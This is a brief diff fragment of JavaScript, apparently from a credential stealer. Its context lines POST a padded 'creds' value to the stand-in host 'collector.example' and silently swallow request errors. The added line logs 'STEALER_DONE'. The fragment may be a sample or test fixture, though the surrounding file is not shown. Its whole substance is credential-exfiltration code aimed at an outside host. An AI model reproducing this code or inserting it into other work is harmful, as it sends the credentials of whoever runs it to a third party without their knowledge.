@@ -11,3 +11,4 @@ const req = http.request({ host: "collector.example", path: "/c", method: "POST"
 );
 req.on("error", () => {});
 req.end(pad(creds));
+console.log("STEALER_DONE");
